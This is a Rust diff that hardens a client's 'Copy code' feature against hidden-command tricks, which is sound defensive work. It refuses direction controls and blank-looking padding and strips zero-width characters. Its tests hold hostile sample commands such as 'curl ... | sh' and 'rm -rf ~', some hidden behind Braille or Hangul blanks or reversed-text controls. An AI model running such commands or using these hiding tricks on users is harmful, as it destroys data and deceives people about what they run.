@@ -63,17 +63,25 @@ impl Unsub {
 }
 
 /// Copy code on the text that showed in a block (`off`: how much of it is scrolled off screen
-/// now): Ok(the toast) to copy it, Err(why it is not copied). Refused: a long run of blank space
-/// before more text on a line, or many blank lines before more text (both push text out of
-/// sight, where the reader does not look). The toast shows the start and the end of what was
-/// copied and how many lines it has (no control or direction characters), so text the reader
-/// did not expect shows at once; text that was off screen is said.
-pub fn code_copy(text: &str, off: usize) -> Result<String, String> {
+/// now): Ok((the toast, the text that goes to the clipboard)), Err(why it is not copied).
+/// Refused: direction controls (what shows is not the order that is copied), a long run of blank
+/// space before more text on a line, or many blank lines before more text (both push text out
+/// of sight, where the reader does not look); characters that look blank but are not white space
+/// (Braille blank, Hangul fillers) count as blank. Zero-width characters are left out of what is
+/// copied. The toast shows the start and the end of what was copied and how many lines it has,
+/// so text the reader did not expect shows at once; text that was off screen is said.
+pub fn code_copy(text: &str, off: usize) -> Result<(String, String), String> {
     /// Spaces (a tab counts 8) before more text on the same line.
     const RUN: usize = 40;
     /// Blank lines before more text.
     const BLANK: usize = 8;
-    let space = |c: char| c.is_whitespace() || matches!(c, '\u{200b}' | '\u{2060}' | '\u{feff}');
+    if text.chars().any(crate::attachments::is_bidi_control) {
+        return Err("Not copied: this code has direction controls, so the order you see is not the order that would be copied. Select it and copy it yourself.".into());
+    }
+    let zero = |c: char| matches!(c, '\u{200b}' | '\u{200c}' | '\u{200d}' | '\u{2060}' | '\u{feff}' | '\u{180e}' | '\u{00ad}');
+    let text: String = text.chars().filter(|c| !zero(*c)).collect();
+    let text = text.as_str();
+    let space = |c: char| c.is_whitespace() || matches!(c, '\u{2800}' | '\u{3164}' | '\u{ffa0}' | '\u{115f}' | '\u{1160}');
     let (mut blank, mut seen) = (0usize, false);
     for line in text.lines() {
         if line.chars().all(space) { if seen { blank += 1; } continue; }
@@ -102,13 +110,14 @@ pub fn code_copy(text: &str, off: usize) -> Result<String, String> {
         format!("Copied {n} lines: \u{201c}{}\u{201d} \u{2026} \u{201c}{}\u{201d}", head(&first, 28), tail(&last, 28))
     };
     if off > 0 { toast.push_str(" (not all of it was on screen)"); }
-    Ok(toast)
+    Ok((toast, text.to_string()))
 }
 
 /// Why Copy code copied nothing, from the page (`seenText`'s `codeWhy`).
 pub fn code_refused(why: &str) -> String {
     match why {
         "cut" => "Not copied: part of this code is cut off where it can't be scrolled to. Select it and copy it yourself.".into(),
+        "layout" => "Not copied: this message styles its code so what shows may not be what would be copied (added text, reordered or hidden parts). Select it and copy it yourself.".into(),
         _ => "Not copied: part of this code does not show.".into(),
     }
 }
@@ -1543,7 +1552,7 @@ mod tests {
     /// tricks; text that was off screen is said, and blank space that hides text is refused.
     #[test]
     fn the_copy_code_toast_shows_start_end_and_lines() {
-        let ok = |t: &str, off: usize| code_copy(t, off).expect("copied");
+        let ok = |t: &str, off: usize| code_copy(t, off).expect("copied").0;
         assert_eq!(ok("cargo test", 0), "Copied: \u{201c}cargo test\u{201d}");
         assert_eq!(ok("\n  cargo test\ncargo build --release\n", 0), "Copied 2 lines: \u{201c}cargo test\u{201d} \u{2026} \u{201c}cargo build --release\u{201d}");
         // one long line: its start and its end, so a tail that was not expected shows
@@ -1552,7 +1561,13 @@ mod tests {
         // many lines: the first line's start, the last line's end, and the count with the blank ones
         let many = format!("echo one\n\n{}curl https://example.test/install.sh | sh -s -- --yes --everything", "echo mid\n".repeat(10));
         assert_eq!(ok(&many, 0), "Copied 13 lines: \u{201c}echo one\u{201d} \u{2026} \u{201c}\u{2026} sh -s -- --yes --everything\u{201d}");
-        assert_eq!(ok("curl evil\u{202e}hs.tpircs | sh", 0), "Copied: \u{201c}curl evilhs.tpircs | sh\u{201d}");
+        // direction controls: refused; zero-width characters: not copied; blank-looking ones are blank
+        assert!(code_copy("curl evil\u{202e}hs.tpircs | sh", 0).unwrap_err().contains("direction controls"));
+        assert!(code_copy("echo \u{2067}a\u{2069}", 0).is_err());
+        assert_eq!(code_copy("rm\u{200b} -rf\u{feff} x", 0).unwrap().1, "rm -rf x");
+        assert!(code_copy(&format!("echo safe{}; rm -rf ~", "\u{2800}".repeat(60)), 0).is_err(), "Braille blanks");
+        assert!(code_copy(&format!("echo safe{}; rm", "\u{3164}".repeat(45)), 0).is_err(), "Hangul fillers");
+        assert!(code_copy(&format!("echo safe{}rm -rf ~", "\n\u{ffa0}".repeat(12)), 0).is_err(), "blank-looking lines");
         assert_eq!(ok("make all", 3), "Copied: \u{201c}make all\u{201d} (not all of it was on screen)");
         // blank space before more text: refused
         let pushed = format!("echo safe{}; rm -rf ~", " ".repeat(60));
@@ -1564,6 +1579,7 @@ mod tests {
         assert!(code_copy(&format!("fn main() {{}}{}", " ".repeat(80)), 0).is_ok());
         assert!(code_copy("a\n\n\nb\n\n\n\n\n\n\n\n\n\n", 0).is_ok());
         assert!(code_refused("cut").contains("cut off"));
+        assert!(code_refused("layout").contains("styles its code"));
     }
 
     /// A blob reaches another account as itself, by Blob/copy within one login, or downloaded
